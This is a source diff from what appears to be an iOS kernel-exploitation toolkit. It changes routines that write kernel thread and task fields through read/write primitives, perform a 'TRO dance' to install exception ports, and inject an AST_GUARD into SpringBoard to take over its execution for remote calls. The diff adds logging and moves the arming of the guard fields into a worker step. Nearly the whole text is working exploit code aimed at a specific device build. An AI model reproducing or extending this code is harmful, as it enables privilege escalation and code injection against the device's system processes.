@@ -6392,9 +6392,11 @@ static uint64_t RCBlendDiscriminator(uint32_t flags,
                                      uint64_t discriminator);
 
 static BOOL RCSetThreadState(mach_port_t machThread, uint64_t kernelThread,
-                             RCDuoThreadState *state, NSError **error) {
+                             RCDuoThreadState *state,
+                             krw_log_block_t logger, NSError **error) {
     const KRWDuoRemoteCallOffsets *o = &kKRWDuoRemoteCallOffsetsCurrent;
     uint64_t options = 0;
+    RCLog(logger, @"RC DUO IO phase=tro-helper-options state=begin");
     if (!RCReadSessionBegin(error, @"helper options")) return NO;
     BOOL optionsRead = RCRead64(kernelThread + o->thread_options, &options,
                                 error, @"helper thread options");
@@ -6405,11 +6407,17 @@ static BOOL RCSetThreadState(mach_port_t machThread, uint64_t kernelThread,
         if (error) *error = sessionError;
         return NO;
     }
+    RCLog(logger,
+          @"RC DUO IO phase=tro-helper-options read state=done options=0x%016llx",
+          options);
     uint64_t marked = options | RCThreadInMachException;
     if (!RCWrite64(kernelThread + o->thread_options, marked, error,
                    @"helper TH_IN_MACH_EXCEPTION")) return NO;
+    RCLog(logger, @"RC DUO IO phase=tro-helper-options state=marked");
     kern_return_t kr = thread_set_state(machThread, ARM_THREAD_STATE64,
         (thread_state_t)state, ARM_THREAD_STATE64_COUNT);
+    RCLog(logger,
+          @"RC DUO IO phase=tro-helper-options state=set kr=0x%x", kr);
     NSError *restoreError = nil;
     BOOL restored = RCWrite64(kernelThread + o->thread_options, options,
                               &restoreError, @"helper thread options restore");
@@ -6461,6 +6469,15 @@ static BOOL RCPrepareCrossProcessExceptionReply(
     return YES;
 }
 
+typedef struct {
+    uint64_t guardWordAddress;
+    uint64_t deliverGuardWord;
+    uint64_t machInfoAddress;
+    uint64_t machInfo;
+    uint64_t codeAddress;
+    uint64_t guardCode;
+} RCDuoGuardArmPlan;
+
 /*
  * Kolbicz Cyanide's TRO dance, specialized for iPhone19,4 / 24A94425.
  * XNU signs the exception-action pointer for the real thread; we never copy
@@ -6473,6 +6490,7 @@ static BOOL RCSetExceptionPortWithTRODance(
     exception_mask_t masks, mach_port_t exceptionPort,
     exception_behavior_t behavior, thread_state_flavor_t flavor,
     const RCDuoTROPostWakePlan *postWake,
+    const RCDuoGuardArmPlan *guardArm,
     BOOL *actionsMayBeInstalled, BOOL *dummyMutexSafe,
     BOOL *helperReleased,
     krw_log_block_t logger, NSError **error) {
@@ -6513,6 +6531,8 @@ static BOOL RCSetExceptionPortWithTRODance(
         goto cleanup;
     }
     helperMach = pthread_mach_thread_np(helperPthread);
+    RCLog(logger, @"RC DUO IO phase=tro-helper state=created port=0x%x",
+          helperMach);
     if (!MACH_PORT_VALID(helperMach) ||
         !RCReadSessionBegin(error, @"TRO helper resolution")) {
         goto cleanup;
@@ -6522,6 +6542,9 @@ static BOOL RCSetExceptionPortWithTRODance(
         goto cleanup;
     if (!RCReadSessionEnd(error, @"TRO helper resolution")) goto cleanup;
     readSessionOpen = NO;
+    RCLog(logger,
+          @"RC DUO IO phase=tro-helper state=resolved thread=0x%016llx",
+          helperThread);
     uint64_t dummyMutex = 0;
 
     RCDuoThreadState state = {0};
@@ -6550,7 +6573,7 @@ static BOOL RCSetExceptionPortWithTRODance(
     state.x[2] = exceptionPort;
     state.x[3] = behavior;
     state.x[4] = flavor;
-    if (!RCSetThreadState(helperMach, helperThread, &state, error)) {
+    if (!RCSetThreadState(helperMach, helperThread, &state, logger, error)) {
         goto cleanup;
     }
     RCLog(logger, @"RC DUO ARM HELPER prepared=0x%016llx dummy=0x%016llx",
@@ -6669,6 +6692,14 @@ static BOOL RCSetExceptionPortWithTRODance(
             .flavor = flavor,
         };
         if (postWake) plan.postWake = *postWake;
+        if (guardArm) {
+            plan.armAddress[0] = guardArm->guardWordAddress;
+            plan.armValue[0] = guardArm->deliverGuardWord;
+            plan.armAddress[1] = guardArm->machInfoAddress;
+            plan.armValue[1] = guardArm->machInfo;
+            plan.armAddress[2] = guardArm->codeAddress;
+            plan.armValue[2] = guardArm->guardCode;
+        }
         if (!RCDuoWorkerIOTROBegin(gRCDuoWorkerIO, &plan, error))
             goto cleanup;
         RCLog(logger, @"RC DUO IO phase=owner-store state=done mode=queued-worker");
@@ -7131,7 +7162,7 @@ BOOL krw_duo_owned_helper_probe(RCDuoWorkerIO *io,
         selfTask, selfTask, targetThread, targetTro,
         targetCtid, dummyMach, dummyThread, dummyTro, masks, exceptionPort,
         EXCEPTION_STATE | MACH_EXCEPTION_CODES, ARM_THREAD_STATE64, NULL,
-        &actionsMayBeInstalled, &dummyMutexSafe, &helperReleased,
+        NULL, &actionsMayBeInstalled, &dummyMutexSafe, &helperReleased,
         logger, &operationError);
     if (handoffPassed && dummyMutexSafe) {
         exception_mask_t returnedMasks[EXC_TYPES_COUNT] = {0};
@@ -7567,7 +7598,7 @@ static BOOL RCAcquireTargetTaskPort(
             selfTask, targetTask, targetThread, targetTro, targetCtid,
             dummyMach, dummyThread, dummyTro, masks, exceptionPort,
             EXCEPTION_DEFAULT | MACH_EXCEPTION_CODES,
-            ARM_THREAD_STATE64, &postWake,
+            ARM_THREAD_STATE64, &postWake, NULL,
             &actionsMayBeInstalled, &dummyMutexSafe, &helperReleased,
             logger, &operationError)) goto cleanup;
     actionsMayBeInstalled = YES;
@@ -9899,46 +9930,16 @@ static BOOL RCRunDuoRemoteCall(BOOL runOverlay,
     // intentionally an exact (potentially decreasing) update. Preserve the
     // neighboring task field and mutate SpringBoard only after the signer,
     // dummy thread, and exception port are all prepared.
-    guardPatched = YES;
-    if (!RCWrite64(guardWordAddress, deliverGuardWord, &operationError,
-                   @"task_exc_guard delivery")) goto cleanup;
-    uint64_t guardReadback = 0;
-    if (!RCRead64(guardWordAddress, &guardReadback, &operationError,
-                  @"task_exc_guard delivery readback") ||
-        guardReadback != deliverGuardWord) {
-        if (!operationError) operationError = RCError(66,
-            [NSString stringWithFormat:
-                @"task_exc_guard readback mismatch: got=0x%016llx expected=0x%016llx",
-                guardReadback, deliverGuardWord]);
-        goto cleanup;
-    }
+    // The guard fields are armed inside the worker TRO script's Trigger step,
+    // after the helper has installed the live exception port and immediately
+    // before AST_GUARD.  Keeping them unmodified through the whole TRO setup
+    // avoids any armed-but-unhandled window on SpringBoard's main thread.
     RCLog(logger,
-        @"RC DUO GUARD address=0x%016llx original=0x%016llx deliver=0x%016llx",
+        @"RC DUO GUARD address=0x%016llx original=0x%016llx deliver=0x%016llx deferred=1",
         guardWordAddress, originalGuardWord, deliverGuardWord);
-
-    // Prepare and verify every target-thread field before the TRO swap.  Once
-    // exception actions are installed the old threads_ro allocation may be
-    // retired, so no slow read is allowed between helper completion and AST.
-    if (!RCWriteMonotonicMax64(machInfoAddress, machInfo, &operationError,
-                   @"thread mach_exc guard type")) goto cleanup;
-    guardFieldsPatched = YES;
-    if (!RCWriteMonotonicMax64(codeAddress, guardCode, &operationError,
-                   @"thread mach_exc guard code")) goto cleanup;
-    uint64_t armedMachInfo = 0, armedCode = 0;
-    if (!RCRead64(machInfoAddress, &armedMachInfo, &operationError,
-                  @"thread mach_exc guard type readback") ||
-        !RCRead64(codeAddress, &armedCode, &operationError,
-                  @"thread mach_exc guard code readback") ||
-        armedMachInfo != machInfo || armedCode != guardCode) {
-        if (!operationError) operationError = RCError(64,
-            [NSString stringWithFormat:
-                @"thread guard-field readback mismatch: info=0x%016llx/0x%016llx code=0x%016llx/0x%016llx",
-                armedMachInfo, machInfo, armedCode, guardCode]);
-        goto cleanup;
-    }
     RCLog(logger,
-        @"RC DUO INJECT fields_ready=1 info=0x%016llx code=0x%016llx",
-        armedMachInfo, armedCode);
+        @"RC DUO INJECT fields_ready=1 info=0x%016llx code=0x%016llx deferred=1",
+        machInfo, guardCode);
 
     if (!RCReadSessionEnd(&operationError,
                           @"remote-call discovery")) goto cleanup;
@@ -9957,21 +9958,33 @@ static BOOL RCRunDuoRemoteCall(BOOL runOverlay,
         .restoreAddress = { machInfoAddress, codeAddress },
         .restoreValue = { originalMachInfo, originalCode },
     };
+    RCDuoGuardArmPlan guardArm = {
+        .guardWordAddress = guardWordAddress,
+        .deliverGuardWord = deliverGuardWord,
+        .machInfoAddress = machInfoAddress,
+        .machInfo = machInfo,
+        .codeAddress = codeAddress,
+        .guardCode = guardCode,
+    };
+    guardPatched = YES;
+    guardFieldsPatched = YES;
     if (!RCSetExceptionPortWithTRODance(
             selfTask, targetTask, targetThread,
             targetTro,
             targetCtid,
             dummyThreadMach, dummyThread, dummyTro, masks, exceptionPort,
             EXCEPTION_STATE | MACH_EXCEPTION_CODES,
-            ARM_THREAD_STATE64, &postWake,
+            ARM_THREAD_STATE64, &postWake, &guardArm,
             &actionsMayBeInstalled, &dummyMutexSafe, NULL,
             logger, &operationError)) goto cleanup;
     actionsMayBeInstalled = YES;
-    // The worker issues AST_GUARD only after the exception action is live;
-    // the validated exception message is the authoritative completion proof.
+    // The worker arms the guard fields and issues AST_GUARD only after the
+    // exception action is live; the validated exception message is the
+    // authoritative completion proof.
     injectionPatched = YES;
-    RCLog(logger, @"RC DUO INJECT ast=0x%x code=0x%016llx state=issued",
-          RCASTGuard, guardCode);
+    RCLog(logger,
+        @"RC DUO INJECT ast=0x%x code=0x%016llx state=issued armed=worker-trigger",
+        RCASTGuard, guardCode);
 
     if (!RCWaitException(exceptionPort, &firstException, 10000,
                          &operationError, @"SpringBoard EXC_GUARD")) {
